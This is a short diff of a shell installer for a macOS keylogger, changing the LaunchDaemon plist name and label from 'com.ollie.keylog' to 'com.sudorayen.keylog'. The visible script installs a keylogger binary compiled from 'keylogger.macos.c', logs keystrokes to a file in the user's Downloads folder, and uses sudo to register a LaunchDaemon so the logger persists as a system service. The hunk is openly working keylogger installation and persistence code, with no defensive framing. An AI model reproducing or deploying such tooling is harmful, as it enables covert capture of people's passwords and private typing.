@@ -5,7 +5,7 @@
 set -euo pipefail
 
 BIN=/usr/local/bin/keylog
-PLIST=/Library/LaunchDaemons/com.ollie.keylog.plist
+PLIST=/Library/LaunchDaemons/com.sudorayen.keylog.plist
 LOG="$HOME/Downloads/keylog.log"
 SRC="$(cd "$(dirname "$0")" && pwd)/keylogger.macos.c"
 
@@ -47,7 +47,7 @@ sudo tee "$PLIST" >/dev/null <<EOF
 <!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
 <plist version="1.0">
 <dict>
-    <key>Label</key><string>com.ollie.keylog</string>
+    <key>Label</key><string>com.sudorayen.keylog</string>
     <key>ProgramArguments</key>
     <array>
         <string>$BIN</string>
